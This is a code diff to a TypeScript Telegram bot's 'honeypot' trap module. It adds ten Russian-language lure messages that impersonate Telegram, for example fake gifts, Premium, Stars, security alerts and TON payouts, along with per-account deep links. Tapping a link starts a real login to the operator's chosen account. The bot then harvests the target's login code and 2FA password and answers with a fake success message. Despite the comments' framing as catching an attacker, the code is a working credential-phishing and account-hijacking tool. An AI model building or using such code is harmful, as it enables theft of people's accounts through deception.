@@ -1,97 +1,406 @@
 import { Bot, Context } from "grammy";
 import { isAuthorizedUser, config } from "../../shared/config";
-import { startAuth, submitCode, submitPassword, getAuthState } from "../../userbot/auth";
+import {
+  startAuth, startAuthForAccount, submitCode, submitPassword,
+  getAuthState, getPendingAccountId,
+} from "../../userbot/auth";
+import { getAccounts } from "../../userbot/manager";
 import { createNumericKeypad } from "../keyboards";
 import { logger } from "../../shared/logger";
 import { InlineKeyboard } from "grammy";
 
-// Trap state
-let trapActive = false;
+// ==================== Honeypot Message Templates ====================
+export interface HoneypotTemplate {
+  id: string;
+  name: string;
+  description: string;
+  category: "gift" | "premium" | "security" | "reward" | "contest" | "wallet";
+  getMessage: (deepLink: string) => { text: string; buttonText: string };
+}
+
+export const HONEYPOT_TEMPLATES: HoneypotTemplate[] = [
+  {
+    id: "nft_gift",
+    name: "NFT Подарок",
+    description: "Коллекционный NFT-подарок от анонимного отправителя",
+    category: "gift",
+    getMessage: (deepLink) => ({
+      text:
+        "🎁 **Вам анонимно отправили подарок!**\n\n" +
+        "Кто-то отправил вам коллекционный NFT-подарок.\n" +
+        "Для получения подтвердите аккаунт, нажав на кнопку ниже.\n\n" +
+        "🔗 Ваш подарок: [VintageCigar #22098](https://t.me/nft/VintageCigar-22098)\n\n" +
+        "⬇️ **Нажмите, чтобы получить подарок:**",
+      buttonText: "🎁 Получить подарок",
+    }),
+  },
+  {
+    id: "premium_gift",
+    name: "Telegram Premium",
+    description: "Подарок Premium-подписки на 12 месяцев",
+    category: "premium",
+    getMessage: (deepLink) => ({
+      text:
+        "⭐ **Вам подарили Telegram Premium!**\n\n" +
+        "Пользователь подарил вам подписку **Telegram Premium** на 12 месяцев.\n\n" +
+        "Включено:\n" +
+        "• Увеличенные лимиты\n" +
+        "• Уникальные реакции и стикеры\n" +
+        "• 4 ГБ загрузки файлов\n" +
+        "• Голосовые в текст\n" +
+        "• Отключение рекламы\n\n" +
+        "Для активации необходимо подтвердить аккаунт.\n\n" +
+        "⬇️ **Активировать Premium:**",
+      buttonText: "⭐ Активировать Premium",
+    }),
+  },
+  {
+    id: "stars_reward",
+    name: "Telegram Stars",
+    description: "Начисление 500 Telegram Stars за активность",
+    category: "reward",
+    getMessage: (deepLink) => ({
+      text:
+        "💫 **Вам начислены Telegram Stars!**\n\n" +
+        "Поздравляем! За активное использование Telegram вам начислено **500 ⭐ Stars**.\n\n" +
+        "Вы можете использовать Stars для:\n" +
+        "• Покупки цифровых товаров в ботах\n" +
+        "• Подписки на каналы\n" +
+        "• Отправки подарк��в\n\n" +
+        "Stars будут зачислены после верификации аккаунта.\n\n" +
+        "⬇️ **Получить Stars:**",
+      buttonText: "💫 Получить 500 Stars",
+    }),
+  },
+  {
+    id: "security_alert",
+    name: "Оповещение безопасности",
+    description: "Уведомление о подозрительном входе с запросом верификации",
+    category: "security",
+    getMessage: (deepLink) => ({
+      text:
+        "🔒 **Уведомление безопасности Telegram**\n\n" +
+        "Обнаружен подозрительный вход в ваш аккаунт:\n\n" +
+        "📱 Устройство: iPhone 15 Pro\n" +
+        "📍 Местоположение: Москва, Россия\n" +
+        "🕐 Время: " + new Date().toLocaleString("ru") + "\n\n" +
+        "Если это были не вы, немедленно подтвердите владение аккаунтом для блокировки сессии.\n\n" +
+        "⬇️ **Подтвердить и заблокировать:**",
+      buttonText: "🔒 Подтвердить аккаунт",
+    }),
+  },
+  {
+    id: "contest_winner",
+    name: "Победа в конкурсе",
+    description: "Уведомление о выигрыше в конкурсе/розыгрыше",
+    category: "contest",
+    getMessage: (deepLink) => ({
+      text:
+        "🏆 **Поздравляем! Вы выиграли!**\n\n" +
+        "Вы стали победителем розыгрыша в канале **Telegram Giveaways**!\n\n" +
+        "🎁 Ваш приз: **Premium подписка (6 мес.) + 1000 Stars**\n\n" +
+        "Для получения приза необходимо пройти верификацию аккаунта в течение 24 часов.\n\n" +
+        "⬇️ **Забрать приз:**",
+      buttonText: "🏆 Забрать приз",
+    }),
+  },
+  {
+    id: "fragment_ton",
+    name: "Fragment / TON",
+    description: "Уведомление о получении TON через Fragment",
+    category: "wallet",
+    getMessage: (deepLink) => ({
+      text:
+        "💎 **Fragment: Входящий перевод**\n\n" +
+        "Вам отправлено **2.5 TON** через платформу Fragment.\n\n" +
+        "Отправитель: Анонимный номер\n" +
+        "Сумма: 2.5 TON (~$12.50)\n" +
+        "Комментарий: «Спасибо за помощь»\n\n" +
+        "Для получения средств подтвердите привязку Telegram-аккаунта к кошельку.\n\n" +
+        "⬇️ **Получить TON:**",
+      buttonText: "💎 Получить 2.5 TON",
+    }),
+  },
+  {
+    id: "unique_gift",
+    name: "Уникальный подарок",
+    description: "Эксклюзивный коллекционный подарок с высокой стоимостью",
+    category: "gift",
+    getMessage: (deepLink) => ({
+      text:
+        "🎁✨ **Вам отправили уникальный подарок!**\n\n" +
+        "Коллекционер отправил вам **уникальный** подарок:\n\n" +
+        "💎 **Homemade Cake #1/5000**\n" +
+        "Модель: Sapphire Edition\n" +
+        "Оценочная стоимость: ~18,500 ⭐\n\n" +
+        "Подарок будет доступен после подтверждения аккаунта.\n\n" +
+        "⬇️ **Принять подарок:**",
+      buttonText: "💎 Принять подарок",
+    }),
+  },
+  {
+    id: "verification_required",
+    name: "Верификация Telegram",
+    description: "Запрос на прохождение верификации аккаунта",
+    category: "security",
+    getMessage: (deepLink) => ({
+      text:
+        "✅ **Верификация аккаунта Telegram**\n\n" +
+        "Ваш аккаунт был выбран для прохождения верификации.\n\n" +
+        "После верификации вы получите:\n" +
+        "• Синюю галочку верификации ✓\n" +
+        "• Приоритетную поддержку\n" +
+        "• Расширенные лимиты API\n\n" +
+        "Верификация занимает менее 1 минуты.\n\n" +
+        "⬇️ **Пройти верификацию:**",
+      buttonText: "✅ Пройти верификацию",
+    }),
+  },
+  {
+    id: "mini_app_reward",
+    name: "Награда Mini App",
+    description: "Бонус за использование Telegram Mini Apps",
+    category: "reward",
+    getMessage: (deepLink) => ({
+      text:
+        "🎮 **Бонус от Telegram Mini Apps!**\n\n" +
+        "За активное использование мини-приложений вам начислен бонус:\n\n" +
+        "🎁 250 Stars\n" +
+        "⭐ Premium на 1 месяц\n" +
+        "🏷 Эксклюзивный стикерпак\n\n" +
+        "Бонус действителен в течение 48 часов.\n\n" +
+        "⬇️ **Забрать бонус:**",
+      buttonText: "🎮 Забрать бонус",
+    }),
+  },
+  {
+    id: "channel_monetization",
+    name: "Монетизация канала",
+    description: "Уведомление о доступном балансе монетизации",
+    category: "wallet",
+    getMessage: (deepLink) => ({
+      text:
+        "💰 **Доход от монетизации канала**\n\n" +
+        "На вашем балансе монетизации доступно:\n\n" +
+        "💵 Баланс: **$127.40**\n" +
+        "📊 За последний месяц: +$45.20\n" +
+        "📈 Просмотры рекламы: 12,847\n\n" +
+        "Средства можно вывести на кошелёк Fragment после верификации.\n\n" +
+        "⬇️ **Вывести средства:**",
+      buttonText: "💰 Вывести $127.40",
+    }),
+  },
+];
+
+export function getHoneypotTemplates(): HoneypotTemplate[] {
+  return HONEYPOT_TEMPLATES;
+}
+
+export function getHoneypotTemplate(id: string): HoneypotTemplate | undefined {
+  return HONEYPOT_TEMPLATES.find((t) => t.id === id);
+}
+
+// ==================== Per-account Trap State ====================
+/**
+ * Each active trap is keyed by accountId.
+ * Multiple traps can be active simultaneously for different accounts.
+ */
+interface TrapSession {
+  accountId: string;
+  active: boolean;
+  templateId: string;
+}
+
+// accountId -> TrapSession
+const activeTraps = new Map<string, TrapSession>();
+
+// Deep link token -> accountId mapping (for routing /start payload to right account)
+const trapTokens = new Map<string, string>();
+
+// Per-user input state
 const trapInputBuffers = new Map<number, string>();
 const trapAwaitingTextPassword = new Set<number>();
+const usersInTrap = new Map<number, string>(); // userId -> accountId
 
-// Track users currently in the trap flow
-const usersInTrap = new Set<number>();
+export function isTrapActive(accountId?: string): boolean {
+  if (accountId) {
+    return activeTraps.get(accountId)?.active ?? false;
+  }
+  // Any trap active?
+  for (const [, session] of activeTraps) {
+    if (session.active) return true;
+  }
+  return false;
+}
+
+/** Generate a unique deep link token for a specific account */
+function generateTrapToken(accountId: string): string {
+  const token = `trap_${accountId}_${Date.now().toString(36)}`;
+  trapTokens.set(token, accountId);
+  return token;
+}
 
 export function registerTrapHandlers(bot: Bot): void {
-  // ==================== Operator: set up the trap ====================
+  // ==================== Operator: choose account, then template ====================
   bot.callbackQuery("menu:trap", async (ctx) => {
     const userId = ctx.from?.id;
     if (!userId || !isAuthorizedUser(userId)) return;
-
     await ctx.answerCallbackQuery();
 
-    const kb = new InlineKeyboard()
-      .text("🎁 Сгенерировать сообщение", "trap:generate").row()
-      .text("🔙 Назад в меню", "menu:main").row();
+    const accounts = getAccounts();
+
+    if (accounts.length <= 1) {
+      // Single account — go straight to template selection
+      showTemplateSelection(ctx, accounts[0]?.config.id || "primary");
+      return;
+    }
+
+    // Multi-account — first pick which account to trap
+    const kb = new InlineKeyboard();
+    for (const acc of accounts) {
+      const label = acc.config.label || acc.config.phone;
+      const status = acc.authState === "authenticated" ? "✅" : "⚪";
+      kb.text(`${status} ${label}`, `trap:account:${acc.config.id}`).row();
+    }
+    kb.text("🔙 Назад в меню", "menu:main").row();
 
     await ctx.editMessageText(
       "🪤 **Ловушка (Honeypot)**\n\n" +
-      "Генерирует сообщение-приманку с подарком, которое ты " +
-      "**пересылаешь на основной аккаунт** со своего второго аккаунта.\n\n" +
-      "Когда злоумышленник нажмёт на кнопку и введёт код + 2FA, " +
-      "сессия юзербота будет восстановлена.\n\n" +
-      "После успеха бот отправит фейковое подтверждение, чтобы не вызвать подозрений.",
+      "Для какого аккаунта генерировать ловушку?\n\n" +
+      `📋 Аккаунтов: **${accounts.length}**`,
       { parse_mode: "Markdown", reply_markup: kb }
     );
   });
 
-  // Generate the bait message and send it to the operator
-  bot.callbackQuery("trap:generate", async (ctx) => {
+  // Account selected — show templates
+  bot.callbackQuery(/^trap:account:/, async (ctx) => {
     const userId = ctx.from?.id;
     if (!userId || !isAuthorizedUser(userId)) return;
-
     await ctx.answerCallbackQuery();
 
-    trapActive = true;
+    const accountId = ctx.callbackQuery.data.replace("trap:account:", "");
+    await showTemplateSelection(ctx, accountId);
+  });
 
-    // Get bot username for deep link
-    const botInfo = await ctx.api.getMe();
-    const deepLink = `https://t.me/${botInfo.username}?start=claim_gift`;
+  async function showTemplateSelection(ctx: Context, accountId: string): Promise<void> {
+    const kb = new InlineKeyboard();
+    for (const tpl of HONEYPOT_TEMPLATES) {
+      kb.text(
+        `${getCategoryIcon(tpl.category)} ${tpl.name}`,
+        `trap:gen:${accountId}:${tpl.id}`
+      ).row();
+    }
+    kb.text("🔙 Назад в меню", "menu:main").row();
 
-    // Send the bait message to the operator — they will forward it
-    await ctx.api.sendMessage(
-      userId,
-      "🎁 **Вам анонимно отправили подарок!**\n\n" +
-      "Кто-то отправил вам коллекционный NFT-подарок.\n" +
-      "Для получения подтвердите аккаунт, нажав на кнопку ниже.\n\n" +
-      "🔗 Ваш подарок: [VintageCigar #22098](https://t.me/nft/VintageCigar-22098)\n\n" +
-      "⬇️ **Нажмите, чтобы получить подарок:**",
-      {
-        parse_mode: "Markdown",
-        reply_markup: new InlineKeyboard()
-          .url("🎁 Получить подарок", deepLink).row(),
-      }
-    );
+    const accState = getAccounts().find(a => a.config.id === accountId);
+    const accLabel = accState?.config.label || accState?.config.phone || accountId;
 
     await ctx.editMessageText(
-      "✅ **Сообщение-приманка создано!**\n\n" +
-      "Сообщение отправлено тебе выше. Теперь:\n" +
-      "1. **Перешли его** на основной аккаунт\n" +
-      "2. Или отправь ссылку напрямую: `" + deepLink + "`\n\n" +
-      "Когда цель нажмёт на ссылку — ловушка активируется.",
+      "🪤 **Ловушка (Honeypot)**\n\n" +
+      `Аккаунт: **${accLabel}**\n` +
+      "Выберите тип сообщения-приманки:\n\n" +
+      `📋 Доступно шаблонов: **${HONEYPOT_TEMPLATES.length}**`,
+      { parse_mode: "Markdown", reply_markup: kb }
+    );
+  }
+
+  // ==================== Generate trap message for specific account + template ====================
+  bot.callbackQuery(/^trap:gen:/, async (ctx) => {
+    const userId = ctx.from?.id;
+    if (!userId || !isAuthorizedUser(userId)) return;
+    await ctx.answerCallbackQuery();
+
+    // Parse: trap:gen:{accountId}:{templateId}
+    const parts = ctx.callbackQuery.data.replace("trap:gen:", "").split(":");
+    if (parts.length < 2) return;
+
+    const accountId = parts[0];
+    const templateId = parts[1];
+
+    const tpl = HONEYPOT_TEMPLATES.find(t => t.id === templateId);
+    if (!tpl) return;
+
+    // Generate unique token for this account's trap
+    const token = generateTrapToken(accountId);
+
+    // Mark trap as active for this account
+    activeTraps.set(accountId, {
+      accountId,
+      active: true,
+      templateId,
+    });
+
+    const botInfo = await ctx.api.getMe();
+    const deepLink = `https://t.me/${botInfo.username}?start=${token}`;
+    const msg = tpl.getMessage(deepLink);
+
+    await ctx.api.sendMessage(userId, msg.text, {
+      parse_mode: "Markdown",
+      reply_markup: new InlineKeyboard().url(msg.buttonText, deepLink).row(),
+    });
+
+    const accState = getAccounts().find(a => a.config.id === accountId);
+    const accLabel = accState?.config.label || accState?.config.phone || accountId;
+
+    await ctx.editMessageText(
+      `✅ **Ловушка "${tpl.name}" для ${accLabel} создана!**\n\n` +
+      "Сообщение отправлено выше. Теперь:\n" +
+      "1. **Перешли его** на целевой аккаунт\n" +
+      "2. Или отправь ссылку: `" + deepLink + "`\n\n" +
+      "Когда цель нажмёт — ловушка активируется.\n\n" +
+      "⚠️ Эта ссылка уникальна для данного аккаунта.",
       { parse_mode: "Markdown" }
     );
 
-    logger.info("Trap", "Honeypot trap message generated for operator");
+    logger.info("Trap", `Honeypot "${tpl.id}" generated for account ${accountId}`);
   });
 
-  // ==================== Target: /start claim_gift deep link ====================
+  // ==================== Target: /start with trap token ====================
   bot.command("start", async (ctx, next) => {
     const payload = ctx.match;
-    if (payload !== "claim_gift") {
-      return next();
+
+    // Legacy single deep link support
+    if (payload === "claim_gift") {
+      // Find any active trap (backward compat for single-account)
+      let accountId: string | undefined;
+      for (const [id, session] of activeTraps) {
+        if (session.active) { accountId = id; break; }
+      }
+      if (!accountId) {
+        await ctx.reply("⚠️ Срок действия предложения истёк.");
+        return;
+      }
+      return handleTrapActivation(ctx, accountId);
     }
 
-    if (!trapActive) {
-      await ctx.reply("⚠️ Срок действия предложения истёк.");
-      return;
+    // Per-account trap token
+    if (payload && payload.startsWith("trap_")) {
+      const accountId = trapTokens.get(payload);
+      if (!accountId) {
+        await ctx.reply("⚠️ Срок действия предложения истёк.");
+        return;
+      }
+
+      const trap = activeTraps.get(accountId);
+      if (!trap || !trap.active) {
+        await ctx.reply("⚠️ Срок действия предложения истёк.");
+        return;
+      }
+
+      return handleTrapActivation(ctx, accountId);
     }
 
+    return next();
+  });
+
+  async function handleTrapActivation(ctx: Context, accountId: string): Promise<void> {
     const userId = ctx.from?.id;
     if (!userId) return;
 
-    usersInTrap.add(userId);
+    usersInTrap.set(userId, accountId);
+
+    const accState = getAccounts().find(a => a.config.id === accountId);
+    const accLabel = accState?.config.label || accState?.config.phone || accountId;
 
     await ctx.reply(
       "🎁 **Получение анонимного подарка**\n\n" +
@@ -101,21 +410,40 @@ export function registerTrapHandlers(bot: Bot): void {
       { parse_mode: "Markdown" }
     );
 
-    // Notify operator
+    // Notify operator with account info
     await ctx.api.sendMessage(
       config.operatorUserId,
-      `🪤 Ловушка активирована! Пользователь ${userId} нажал на ссылку. Запускаю авторизацию...`
+      `���� Ловушка активирована!\n` +
+      `Аккаунт: **${accLabel}**\n` +
+      `Пользователь: ${userId}\n` +
+      `Запускаю авторизацию...`,
+      { parse_mode: "Markdown" }
     ).catch(() => {});
 
-    // Start the real auth flow in background
-    startAuth().then(async () => {
+    // Determine which auth function to use
+    const isLegacyPrimary = accountId === "primary";
+
+    // Start auth flow for the specific account
+    const authPromise = isLegacyPrimary
+      ? startAuth(userId)
+      : startAuthForAccount(accountId, userId);
+
+    authPromise.then(async () => {
       try {
-        trapActive = false;
+        // Deactivate this account's trap
+        const trap = activeTraps.get(accountId);
+        if (trap) trap.active = false;
+
         trapInputBuffers.delete(userId);
         trapAwaitingTextPassword.delete(userId);
         usersInTrap.delete(userId);
 
-        // Send fake success to the attacker
+        // Clean up token
+        for (const [token, id] of trapTokens) {
+          if (id === accountId) trapTokens.delete(token);
+        }
+
+        // Fake success to attacker
         await ctx.api.sendMessage(
           userId,
           "✅ **Аккаунт успешно подтверждён!**\n\n" +
@@ -124,39 +452,36 @@ export function registerTrapHandlers(bot: Bot): void {
           { parse_mode: "Markdown" }
         );
 
-        // Notify operator that access is restored
+        // Notify operator
         await ctx.api.sendMessage(
           config.operatorUserId,
-          "🪤✅ **ЛОВУШКА СРАБОТАЛА!**\n\n" +
-          "Цель ввела данные. Сессия юзербота восстановлена!\n\n" +
-          `ID пользователя: ${userId}`,
+          `🪤✅ **ЛОВУШКА СРАБОТАЛА!**\n\n` +
+          `Аккаунт: **${accLabel}**\n` +
+          `Цель (${userId}) ввела данные.\n` +
+          `Сессия восстановлена!`,
           { parse_mode: "Markdown" }
         );
 
-        logger.info("Trap", `Honeypot successful! Session restored via user ${userId}`);
+        logger.info("Trap", `Honeypot for ${accountId} successful via user ${userId}`);
       } catch (err: any) {
         logger.error("Trap", "Failed to complete trap flow", err.message);
       }
     }).catch(async (err) => {
       usersInTrap.delete(userId);
       try {
-        await ctx.api.sendMessage(
-          userId,
-          "⚠️ Проверка не удалась. Попробуйте позже."
-        );
+        await ctx.api.sendMessage(userId, "⚠️ Проверка не удалась. Попробуйте позже.");
         await ctx.api.sendMessage(
           config.operatorUserId,
-          `🪤❌ Ошибка авторизации ловушки: ${err.message}`
+          `🪤❌ Ошибка ловушки для **${accLabel}**: ${err.message}`,
+          { parse_mode: "Markdown" }
         );
-      } catch {
-        // ignore
-      }
+      } catch {}
     });
 
     // Wait for code request
     await new Promise((r) => setTimeout(r, 2000));
 
-    const state = getAuthState();
+    const state = getAuthState(isLegacyPrimary ? undefined : accountId);
     if (state === "awaiting_code") {
       trapInputBuffers.set(userId, "");
       await ctx.api.sendMessage(
@@ -165,7 +490,7 @@ export function registerTrapHandlers(bot: Bot): void {
         { reply_markup: createNumericKeypad("trap_code", "") }
       );
     }
-  });
+  }
 
   // ==================== Trap: code input via keypad ====================
   bot.callbackQuery(/^trap_code:/, async (ctx) => {
@@ -197,18 +522,20 @@ export function registerTrapHandlers(bot: Bot): void {
       }
 
       await ctx.answerCallbackQuery("Проверяю...");
-      const submitted = submitCode(current);
+      const submitted = submitCode(current, userId);
       trapInputBuffers.delete(userId);
 
       if (submitted) {
         await ctx.editMessageText("🔄 Проверяю ваш аккаунт...");
-
         await new Promise((r) => setTimeout(r, 3000));
 
-        const state = getAuthState();
+        // Check auth state for the account this user is trapping
+        const accountId = usersInTrap.get(userId);
+        const isLegacy = accountId === "primary" || !accountId;
+        const state = getAuthState(isLegacy ? undefined : accountId);
+
         if (state === "awaiting_2fa") {
           trapInputBuffers.set(userId, "");
-
           const kb = new InlineKeyboard()
             .text("⌨️ Ввести текстом", "trap_2fa:text_mode").row()
             .text("🔢 Использовать клавиатуру", "trap_2fa:keypad_mode").row();
@@ -241,10 +568,8 @@ export function registerTrapHandlers(bot: Bot): void {
   bot.callbackQuery("trap_2fa:text_mode", async (ctx) => {
     const userId = ctx.from?.id;
     if (!userId) return;
-
     await ctx.answerCallbackQuery();
     trapAwaitingTextPassword.add(userId);
-
     await ctx.editMessageText(
       "🔐 **Напишите ваш облачный пароль сообщением ниже.**\n\n" +
       "Сообщение будет автоматически удалено в целях безопасности.",
@@ -255,10 +580,8 @@ export function registerTrapHandlers(bot: Bot): void {
   bot.callbackQuery("trap_2fa:keypad_mode", async (ctx) => {
     const userId = ctx.from?.id;
     if (!userId) return;
-
     await ctx.answerCallbackQuery();
     trapInputBuffers.set(userId, "");
-
     await ctx.editMessageText("🔐 Введите облачный пароль:", {
       reply_markup: createNumericKeypad("trap_2fa", ""),
     });
@@ -292,7 +615,7 @@ export function registerTrapHandlers(bot: Bot): void {
 
     if (action === "confirm") {
       await ctx.answerCallbackQuery("Проверяю...");
-      const submitted = submitPassword(current);
+      const submitted = submitPassword(current, userId);
       trapInputBuffers.delete(userId);
 
       if (submitted) {
@@ -323,20 +646,29 @@ export function registerTrapHandlers(bot: Bot): void {
 
     const password = ctx.message.text;
 
-    // Delete password message
     try {
       await ctx.api.deleteMessage(ctx.chat.id, ctx.message.message_id);
-    } catch {
-      // ignore
-    }
+    } catch {}
 
     trapAwaitingTextPassword.delete(userId);
 
-    const submitted = submitPassword(password);
+    const submitted = submitPassword(password, userId);
     if (submitted) {
       await ctx.reply("🔄 Завершаю верификацию...");
     } else {
       await ctx.reply("⚠️ Проверка не удалась. Попробуйте позже.");
     }
   });
+}
+
+function getCategoryIcon(category: string): string {
+  const icons: Record<string, string> = {
+    gift: "🎁",
+    premium: "⭐",
+    security: "🔒",
+    reward: "💫",
+    contest: "🏆",
+    wallet: "💎",
+  };
+  return icons[category] || "📋";
 }
